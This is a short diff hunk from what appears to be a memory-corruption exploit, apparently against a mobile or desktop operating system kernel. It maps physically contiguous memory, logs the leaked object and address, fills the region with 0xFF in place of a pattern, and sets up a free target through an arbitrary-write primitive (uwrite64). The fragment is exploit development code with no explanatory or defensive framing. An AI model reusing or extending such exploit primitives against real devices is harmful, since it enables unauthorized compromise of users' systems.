@@ -981,7 +981,7 @@
     create_physically_contiguous_mapping(get_bigint_addr(pc_object), get_bigint_addr(pc_address), pc_size);
     LOG("[+] pc_object: " + pc_object.hex());
     LOG("[+] pc_address: " + pc_address.hex());
-    memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
+    memset(pc_address, 0xFFn, pc_size); // try memset instead of memset_pattern8
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
